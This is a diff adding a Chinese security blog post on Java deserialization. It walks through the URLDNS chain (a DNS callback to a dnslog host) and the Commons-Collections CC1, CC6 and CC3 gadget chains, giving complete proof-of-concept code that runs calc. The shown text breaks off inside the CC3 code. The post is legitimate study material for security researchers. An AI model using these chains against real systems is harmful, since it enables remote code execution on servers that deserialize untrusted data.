@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html lang=ch>
+<head>
+    <!-- so meta -->
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="HandheldFriendly" content="True">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1" />
+    <meta name="description" content="序笔者在之前大概的了解了cc链，在这里做一个专区，归纳一下所遇到的反序列化 关于漏洞 我在某src平台挖到了一个java反序列化漏洞，在一个cas认证页面上，其中post参数有execution字段，这个字段是一串经过base64编码的的java序列化数据，头六个字节为aced0005，解出来是org.jasig.spring.webflow.plugin.ClientFlowExecutionR">
+<meta property="og:type" content="article">
+<meta property="og:title" content="反序列化专区（一）">
+<meta property="og:url" content="https://q1ng-li.github.io/2026/10/15/blog54/index.html">
+<meta property="og:site_name" content="q1ng">
+<meta property="og:description" content="序笔者在之前大概的了解了cc链，在这里做一个专区，归纳一下所遇到的反序列化 关于漏洞 我在某src平台挖到了一个java反序列化漏洞，在一个cas认证页面上，其中post参数有execution字段，这个字段是一串经过base64编码的的java序列化数据，头六个字节为aced0005，解出来是org.jasig.spring.webflow.plugin.ClientFlowExecutionR">
+<meta property="og:locale" content="ch_CN">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261021122247957.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261019175950448.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261021110231324.png">
+<meta property="article:published_time" content="2026-10-15T04:30:53.000Z">
+<meta property="article:modified_time" content="2026-10-21T12:53:11.684Z">
+<meta property="article:author" content="q1ng">
+<meta property="article:tag" content="java安全">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://q1ng-li.github.io/images/image-20261021122247957.png">
+    
+    
+        
+          
+              <link rel="shortcut icon" href="/images/1.jpg">
+          
+        
+        
+          
+            <link rel="icon" type="image/png" href="/images/1.jpg" sizes="192x192">
+          
+        
+        
+          
+            <link rel="apple-touch-icon" sizes="180x180" href="/images/1.jpg">
+          
+        
+    
+    <!-- title -->
+    <title>反序列化专区（一）</title>
+    <!-- styles -->
+    
+<link rel="stylesheet" href="/lib/font-awesome/css/font-awesome.min.css">
+
+    
+<link rel="stylesheet" href="/lib/meslo-LG/styles.css">
+
+    
+<link rel="stylesheet" href="/lib/justified-gallery/justifiedGallery.min.css">
+
+    
+<link rel="stylesheet" href="/css/style.css">
+
+    <!-- rss -->
+    
+    
+    <!-- jquery -->
+    
+<script src="/lib/jquery/jquery.min.js"></script>
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+<body>
+    <div class="banner">
+<div id="blogtitel" class="blogtitel">q1ng</div>
+<ul id="wrapper" class="wrapper">
+  <div class="sun">
+    <div class="star"></div>
+  </div>
+  <div class="mercury">
+    <div class="planet">
+      <div class="shadow"></div>
+    </div>
+  </div>
+  <div class="venus">
+    <div class="planet">
+      <div class="shadow"></div>
+    </div>
+  </div>
+  <div class="earth">
+    <div class="planet"><div class="shadow"></div></div>
+  </div>
+  <div class="mars">
+    <div class="planet"><div class="shadow"></div></div>
+  </div>
+  <div class="jupiter">
+    <div class="planet"><div class="shadow"></div></div>
+  </div>
+</ul>
+</div>
+
+    <div class="background">
+      
+        <div id="header-post">
+  <a id="menu-icon" href="#"><i class="fa fa-bars fa-lg"></i></a>
+  <a id="menu-icon-tablet" href="#"><i class="fa fa-bars fa-lg"></i></a>
+  <a id="top-icon-tablet" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');" style="display:none;"><i class="fa fa-chevron-up fa-lg"></i></a>
+  <span id="menu">
+    <span id="nav">
+      <ul>
+         
+          <li><a href="/home/">Home</a></li>
+         
+          <li><a href="/about/">About</a></li>
+         
+          <li><a href="/tags">Tags</a></li>
+         
+          <li><a href="/archives/">Writing</a></li>
+         
+          <li><a target="_blank" rel="noopener" href="http://github.com/tzvetkov75">Projects</a></li>
+        
+      </ul>
+    </span>
+    <br/>
+    <span id="actions">
+      <ul>
+        
+        <li><a class="icon" href="/2026/10/15/blog55/"><i class="fa fa-chevron-left" aria-hidden="true" onmouseover='$("#i-prev").toggle();' onmouseout='$("#i-prev").toggle();'></i></a></li>
+        
+        
+        <li><a class="icon" href="/2026/10/12/blog53/"><i class="fa fa-chevron-right" aria-hidden="true" onmouseover='$("#i-next").toggle();' onmouseout='$("#i-next").toggle();'></i></a></li>
+        
+        <li><a class="icon" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa fa-chevron-up" aria-hidden="true" onmouseover='$("#i-top").toggle();' onmouseout='$("#i-top").toggle();'></i></a></li>
+        <li><a class="icon" href="#"><i class="fa fa-share-alt" aria-hidden="true" onmouseover='$("#i-share").toggle();' onmouseout='$("#i-share").toggle();' onclick='$("#share").toggle();return false;'></i></a></li>
+      </ul>
+      <span id="i-prev" class="info" style="display:none;">Previous post</span>
+      <span id="i-next" class="info" style="display:none;">Next post</span>
+      <span id="i-top" class="info" style="display:none;">Back to top</span>
+      <span id="i-share" class="info" style="display:none;">Share post</span>
+    </span>
+    <br/>
+    <div id="share" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://q1ng-li.github.io/2026/10/15/blog54/"><i class="fa fa-facebook " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://q1ng-li.github.io/2026/10/15/blog54/&text=反序列化专区（一）"><i class="fa fa-twitter " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-linkedin " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://q1ng-li.github.io/2026/10/15/blog54/&is_video=false&description=反序列化专区（一）"><i class="fa fa-pinterest " aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=反序列化专区（一）&body=Check out this article: https://q1ng-li.github.io/2026/10/15/blog54/"><i class="fa fa-envelope " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-get-pocket " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-reddit " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-stumbleupon " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-digg " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://q1ng-li.github.io/2026/10/15/blog54/&name=反序列化专区（一）&description="><i class="fa fa-tumblr " aria-hidden="true"></i></a></li>
+</ul>
+
+    </div>
+    <div id="toc">
+      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%BA%8F"><span class="toc-number">1.</span> <span class="toc-text">序</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%85%B3%E4%BA%8E%E6%BC%8F%E6%B4%9E"><span class="toc-number">2.</span> <span class="toc-text">关于漏洞</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%85%B3%E4%BA%8E%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E9%93%BE"><span class="toc-number">3.</span> <span class="toc-text">关于反序列化链</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#URLDNS"><span class="toc-number">3.1.</span> <span class="toc-text">URLDNS</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC1"><span class="toc-number">3.2.</span> <span class="toc-text">CC1</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC6"><span class="toc-number">3.3.</span> <span class="toc-text">CC6</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC3"><span class="toc-number">3.4.</span> <span class="toc-text">CC3</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC2"><span class="toc-number">3.5.</span> <span class="toc-text">CC2</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC4"><span class="toc-number">3.6.</span> <span class="toc-text">CC4</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC5"><span class="toc-number">3.7.</span> <span class="toc-text">CC5</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC7"><span class="toc-number">3.8.</span> <span class="toc-text">CC7</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CB1"><span class="toc-number">3.9.</span> <span class="toc-text">CB1</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">4.</span> <span class="toc-text">参考</span></a></li></ol>
+    </div>
+  </span>
+</div>
+
+      
+      <div class="content index width mx-auto px2 my4">
+          
+          <article class="post" itemscope itemtype="http://schema.org/BlogPosting">
+  <header>
+    
+    <h1 class="posttitle" itemprop="name headline">
+        反序列化专区（一）
+    </h1>
+
+
+
+    <div class="meta">
+      <span class="author" itemprop="author" itemscope itemtype="http://schema.org/Person">
+        <span itemprop="name">q1ng</span>
+      </span>
+      
+    <div class="postdate">
+        <time datetime="2026-10-15T04:30:53.000Z" itemprop="datePublished">2026-10-15</time>
+    </div>
+
+
+      
+    <div class="article-tag">
+        <i class="fa fa-tag"></i>
+        <a class="tag-link-link" href="/tags/java%E5%AE%89%E5%85%A8/" rel="tag">java安全</a>
+    </div>
+
+
+    </div>
+  </header>
+  
+
+  <div class="content" itemprop="articleBody">
+    <h1 id="序"><a href="#序" class="headerlink" title="序"></a>序</h1><p>笔者在之前大概的了解了cc链，在这里做一个专区，归纳一下所遇到的反序列化</p>
+<h1 id="关于漏洞"><a href="#关于漏洞" class="headerlink" title="关于漏洞"></a>关于漏洞</h1><p><img src="/./../images/image-20261021122247957.png" alt="image-20261021122247957"></p>
+<p>我在某src平台挖到了一个java反序列化漏洞，在一个cas认证页面上，其中post参数有execution字段，这个字段是一串经过base64编码的的java序列化数据，头六个字节为aced0005，解出来是org.jasig.spring.webflow.plugin.ClientFlowExecutionRepository$SerializedFlowExecutionState 这个对象。最终通过ysoserial 生成一个urldns验证的payload.最后在网上搜索发现是一个cve，在此也可以总结反序列化在渗透测试中注意的点</p>
+<p><strong>压缩特征(压缩后一些数据格式改变)</strong></p>
+<ul>
+<li>zip格式特征:PK*</li>
+<li>zip+base64：UE*</li>
+<li>gzip+base64：H4s*</li>
+</ul>
+<p><strong>反序列化数据特征(数据内容+请求类型)</strong></p>
+<ul>
+<li>“AC ED 00 05” in Hex</li>
+<li><em>“rO0” in Base64</em></li>
+<li>Content-type &#x3D; ‘<em>application&#x2F;x-java-serialized-object</em></li>
+</ul>
+<h1 id="关于反序列化链"><a href="#关于反序列化链" class="headerlink" title="关于反序列化链"></a>关于反序列化链</h1><p>对于刚入门反序列化的来说，urldns是不错的选择，由于我之前都接触过，这里快速过一遍</p>
+<h2 id="URLDNS"><a href="#URLDNS" class="headerlink" title="URLDNS"></a>URLDNS</h2><p>Gadget Chain</p>
+<blockquote>
+<p>  HashMap.readObject()</p>
+<p>​       HashMap.putVal()</p>
+<p>​           HashMap.hash()</p>
+<p>​              URL.hashCode()</p>
+</blockquote>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package urldns;<br><br>import java.io.*;<br>import java.net.URL;<br>import java.util.HashMap;<br><br>public class urlDns_demo &#123;<br><br>    /**<br>     * Gadget Chain<br>     * HashMap.readObject()<br>     * HashMap.putVal()<br>     * HashMap.hash()<br>     * URL.hashCode()<br>     */<br>    public static void main(String[] args) throws IOException, ClassNotFoundException &#123;<br><br>        URL url = new URL(&quot;http://q1ng.4kjhj5.dnslog.cn&quot;);<br>        HashMap hm = new HashMap();<br>        hm.put(url,&quot;test&quot;);<br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(hm);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject(); // DNS 请求发出！<br>        ois.close();<br>    &#125;<br>&#125;<br><br></code></pre></td></tr></table></figure>
+
+<p><img src="/./../images/image-20261019175950448.png" alt="image-20261019175950448"></p>
+<p>基于我编写的poc,接下来看看ysoserial怎么编写；大体看了一遍，作者重写了URLStreamHandler类，总的来说，唯一的区别在于作者定义<code>Reflections.setFieldValue(u, &quot;hashCode&quot;, -1);</code> </p>
+<p>于是接下来在调试发现，dns请求在没有经过反序列化就已经解析了，而反序列化后却不会进行dns解析？这是什么原因，会不会和上面的代码有关</p>
+<p>在URL类中有这样的一个代码，用于判断hashcode的值</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">public synchronized int hashCode() &#123;<br>     if (hashCode != -1)<br>         return hashCode;<br><br>     hashCode = handler.hashCode(this);<br>     return hashCode;<br> &#125;<br><br></code></pre></td></tr></table></figure>
+
+<p>而hashcode在经过URL.hashCode()就会改变，到导致hashCode !&#x3D; -1，没有调用handler.hashCode;那么我们就需要通过反射，将hashcode的值改为-1</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">Class cl = url.getClass();<br>Field hascd =cl.getDeclaredField(&quot;hashCode&quot;);<br>hascd.setAccessible(true);<br>hascd.set(url,-1);<br></code></pre></td></tr></table></figure>
+
+<h2 id="CC1"><a href="#CC1" class="headerlink" title="CC1"></a>CC1</h2><p>Gadget Chain</p>
+<blockquote>
+<p>&#x2F;*<br>    Gadget chain:<br>        ObjectInputStream.readObject()<br>            AnnotationInvocationHandler.readObject()<br>                Map(Proxy).entrySet()<br>                    AnnotationInvocationHandler.invoke()<br>                        LazyMap.get()<br>                            ChainedTransformer.transform()<br>                                ConstantTransformer.transform()<br>                                InvokerTransformer.transform()<br>                                    Method.invoke()<br>                                        Class.getMethod()<br>                                InvokerTransformer.transform()<br>                                    Method.invoke()<br>                                        Runtime.getRuntime()<br>                                InvokerTransformer.transform()<br>                                    Method.invoke()<br>                                        Runtime.exec()</p>
+<p>Requires:<br>    commons-collections</p>
+<p> *&#x2F;</p>
+</blockquote>
+<p>以上是官方的调用链</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import org.apache.commons.collections.Transformer;<br>import org.apache.commons.collections.functors.ChainedTransformer;<br>import org.apache.commons.collections.functors.ConstantTransformer;<br>import org.apache.commons.collections.functors.InvokerTransformer;<br>import org.apache.commons.collections.map.LazyMap;<br><br>import java.io.*;<br>import java.lang.annotation.Retention;<br>import java.lang.reflect.*;<br>import java.util.HashMap;<br>import java.util.Map;<br><br>public class cc1_Lazymap &#123;<br>    public static void main(String[] args) throws ClassNotFoundException, NoSuchMethodException, InvocationTargetException, InstantiationException, IllegalAccessException, IOException &#123;<br>        Class&lt;?&gt; clazz = Class.forName(&quot;sun.reflect.annotation.AnnotationInvocationHandler&quot;);<br>        Constructor&lt;?&gt; constructor = clazz.getDeclaredConstructor(Class.class, Map.class);<br>        constructor.setAccessible(true);<br><br>        Transformer obj=  new ConstantTransformer(Runtime.class);<br>        Transformer tf1 = new InvokerTransformer(&quot;getMethod&quot;,new Class[] &#123;String.class, Class[].class &#125;,new Object[] &#123;&quot;getRuntime&quot;, new Class[0]&#125;);<br>        Transformer tf2 = new InvokerTransformer(&quot;invoke&quot;,new Class[] &#123;Object.class, Object[].class&#125;,new Object[] &#123;null, new Object[0]&#125;);<br>        Transformer tf3 = new InvokerTransformer(&quot;exec&quot;,new Class[]&#123;String.class&#125;,new Object[]&#123;&quot;calc&quot;&#125;);<br>        Transformer[] transformers =new Transformer[]&#123;<br>                obj,tf1,tf2,tf3<br>        &#125;;<br>        Transformer transformerChain =new ChainedTransformer(transformers);<br><br>        HashMap innerMap =new HashMap();<br>        Map outMap = LazyMap.decorate(innerMap,transformerChain);<br>        InvocationHandler handler = (InvocationHandler)constructor.newInstance(Retention.class, outMap);<br>        Map proxyMap = (Map) Proxy.newProxyInstance(Map.class.getClassLoader(), new Class[] &#123;Map.class&#125;, handler);<br>        handler = (InvocationHandler) constructor.newInstance(Retention.class,proxyMap);<br><br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(handler);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br>    &#125;<br><br>&#125;<br></code></pre></td></tr></table></figure>
+
+
+
+<p>再介绍一个TransforedMap.环境为jdk8u65</p>
+<p>主要调用链区别在org.apache.commons.collections.map.TransformedMap#checkSetValue</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import org.apache.commons.collections.Transformer;<br>import org.apache.commons.collections.functors.ChainedTransformer;<br>import org.apache.commons.collections.functors.ConstantTransformer;<br>import org.apache.commons.collections.functors.InvokerTransformer;<br>import org.apache.commons.collections.map.TransformedMap;<br><br>import java.io.*;<br>import java.lang.annotation.Retention;<br>import java.lang.reflect.Constructor;<br>import java.lang.reflect.InvocationTargetException;<br>import java.util.HashMap;<br>import java.util.Map;<br><br>public class cc1Transformedmap &#123;<br>    public static void main(String[] args) throws ClassNotFoundException, NoSuchMethodException, InvocationTargetException, InstantiationException, IllegalAccessException, IOException &#123;<br>        Class&lt;?&gt; clazz = Class.forName(&quot;sun.reflect.annotation.AnnotationInvocationHandler&quot;);<br>        Constructor&lt;?&gt; constructor = clazz.getDeclaredConstructor(Class.class, Map.class);<br>        constructor.setAccessible(true);<br><br>        Transformer obj=  new ConstantTransformer(Runtime.class);<br>        Transformer tf1 = new InvokerTransformer(&quot;getMethod&quot;,new Class[] &#123;String.class, Class[].class &#125;,new Object[] &#123;&quot;getRuntime&quot;, new Class[0]&#125;);<br>        Transformer tf2 = new InvokerTransformer(&quot;invoke&quot;,new Class[] &#123;Object.class, Object[].class&#125;,new Object[] &#123;null, new Object[0]&#125;);<br>        Transformer tf3 = new InvokerTransformer(&quot;exec&quot;,new Class[]&#123;String.class&#125;,new Object[]&#123;&quot;calc&quot;&#125;);<br>        Transformer[] transformers =new Transformer[]&#123;<br>                obj,tf1,tf2,tf3<br>        &#125;;<br>        Transformer transformerChain =new ChainedTransformer(transformers);<br>        Map innerMap =new HashMap();<br>        innerMap.put(&quot;value&quot;, &quot;xxxx&quot;);<br><br>        Map outMap = TransformedMap.decorate(innerMap, null, transformerChain);<br><br><br>        Object payload = constructor.newInstance(Retention.class, outMap);<br><br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(payload);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject(); //<br>        ois.close();<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>不过由于高版本即Java 8u71以后的版本中对AnnotationInvocationHandler 的readObject函数进行修改导致无法使用</p>
+<p>接下来看看ysoserial上的写法，大差不差，就不多说啦</p>
+<h2 id="CC6"><a href="#CC6" class="headerlink" title="CC6"></a>CC6</h2><p>前面cc1链提到，高版本的AnnotationInvocationHandler 的readObject函数进行修改导致无法使用；这里就是看看有无其他的类调用了LazyMap.get()，以下是官方的调用链</p>
+<blockquote>
+<p>&#x2F;*<br>    Gadget chain:<br>        java.io.ObjectInputStream.readObject()<br>            java.util.HashSet.readObject()<br>                java.util.HashMap.put()<br>                java.util.HashMap.hash()<br>                    org.apache.commons.collections.keyvalue.TiedMapEntry.hashCode()<br>                    org.apache.commons.collections.keyvalue.TiedMapEntry.getValue()<br>                        org.apache.commons.collections.map.LazyMap.get()<br>                            org.apache.commons.collections.functors.ChainedTransformer.transform()<br>                            org.apache.commons.collections.functors.InvokerTransformer.transform()<br>                            java.lang.reflect.Method.invoke()<br>                                java.lang.Runtime.exec()</p>
+<p>*&#x2F;</p>
+</blockquote>
+<p>拿前面的模板稍微改改即可</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import org.apache.commons.collections.Transformer;<br>import org.apache.commons.collections.functors.ChainedTransformer;<br>import org.apache.commons.collections.functors.ConstantTransformer;<br>import org.apache.commons.collections.functors.InvokerTransformer;<br>import org.apache.commons.collections.keyvalue.TiedMapEntry;<br>import org.apache.commons.collections.map.LazyMap;<br><br>import java.io.*;<br>import java.util.HashMap;<br>import java.util.HashSet;<br>import java.util.Map;<br><br>public class cc6 &#123;<br>    public static void main(String[] args) throws IOException, ClassNotFoundException &#123;<br><br>        Transformer obj=  new ConstantTransformer(Runtime.class);<br>        Transformer tf1 = new InvokerTransformer(&quot;getMethod&quot;,new Class[] &#123;String.class, Class[].class &#125;,new Object[] &#123;&quot;getRuntime&quot;, new Class[0]&#125;);<br>        Transformer tf2 = new InvokerTransformer(&quot;invoke&quot;,new Class[] &#123;Object.class, Object[].class&#125;,new Object[] &#123;null, new Object[0]&#125;);<br>        Transformer tf3 = new InvokerTransformer(&quot;exec&quot;,new Class[]&#123;String.class&#125;,new Object[]&#123;&quot;calc&quot;&#125;);<br>        Transformer[] transformers =new Transformer[]&#123;<br>                obj,tf1,tf2,tf3<br>        &#125;;<br>        Transformer transformerChain =new ChainedTransformer(transformers);<br>        HashMap innerMap =new HashMap();<br>        Map outMap = LazyMap.decorate(innerMap,transformerChain);<br><br>        TiedMapEntry  entry = new TiedMapEntry(outMap,&quot;XXX&quot;);<br>        HashSet hs =new HashSet();<br>        hs.add(entry);<br>        outMap.remove(&quot;XXX&quot;);<br><br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(hs);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br>    &#125;<br>&#125;<br><br></code></pre></td></tr></table></figure>
+
+<h2 id="CC3"><a href="#CC3" class="headerlink" title="CC3"></a>CC3</h2><blockquote>
+<p>&#x2F;*</p>
+<p>Variation on CommonsCollections1 that uses InstantiateTransformer instead of  InvokerTransformer.</p>
+<p>*&#x2F;</p>
+</blockquote>
+<p>按照注释，cc3相比产cc1就是将InvokerTransformer 替换为了 InstantiateTransformer；不过除此之外作者还引入了TemplatesImpl加载字节码的方式。关于类加载我们也有了解过。那么关于替换InvokerTransformer的原因是Serialkiller这样的工具诞生；所以cc3就是为了绕过这样的黑名单</p>
+<p><code>com.sun.org.apache.xalan.internal.xsltc.trax.TrAXFilter</code>  cc3使用该类来代替InvokerTransformer 调用方法</p>
+<p>在调用TransletClassLoader#defineClass() 向前追溯一下调用链</p>
+<blockquote>
+<p>TemplatesImpl#getOutputProperties() -&gt; TemplatesImpl#newTransformer() -&gt;  TemplatesImpl#getTransletInstance() -&gt; TemplatesImpl#defineTransletClasses()  -&gt; TransletClassLoader#defineClass()</p>
+</blockquote>
+<p>和cc1主要区别在如下代码</p>
+<blockquote>
+<p>Transformer[] transformers &#x3D; new Transformer[]{<br>        new ConstantTransformer(TrAXFilter.class),<br>        new InstantiateTransformer(<br>                new Class[] { Templates.class },<br>                new Object[] { templates })<br>};</p>
+</blockquote>
+<p>前面分析了TemplatesImpl类实现类动态字节码加载，不过前提需要调用newTransformer()，恰好在TrAXFilter类中有这么行代码 <code>this._transformer = (TransformerImpl)templates.newTransformer();</code>  又巧合的是InstantiateTransformer类的transform 有<code>Constructor con = ((Class)input).getConstructor(this.iParamTypes); return con.newInstance(this.iArgs);</code></p>
+<p>成功实现闭环，代码如下</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span 